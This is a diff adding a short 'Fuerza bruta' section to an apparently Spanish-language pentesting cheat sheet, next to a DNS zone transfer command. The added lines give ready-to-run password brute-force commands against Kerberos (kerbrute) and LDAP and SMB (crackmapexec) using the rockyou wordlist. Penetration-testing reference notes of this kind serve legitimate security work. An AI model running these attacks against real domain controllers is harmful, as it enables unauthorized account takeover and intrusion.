@@ -35,6 +35,18 @@
 ## Transferencia de zona DNS (Zone Transfer):
 `dnsrecon -d <dominio> -t axfr --server <IP>`
 
+## Fuerza bruta
 
+Sobre protocolo Kerberos:
+
+`./kerbrute bruteuser -dc <IP> -d <dominio> /usr/share/wordlists/rockyou.txt <usuario>`
+
+Sobre protocolo LDAP:
+
+`crackmapexec ldap <IP> -u users.txt -p /usr/share/wordlists/rockyou.txt`
+
+Sobre protocolo SMB:
+
+`crackmapexec smb <IP> -u /tmp/users.txt -p /usr/share/wordlists/rockyou.txt | grep '+'`
 
 
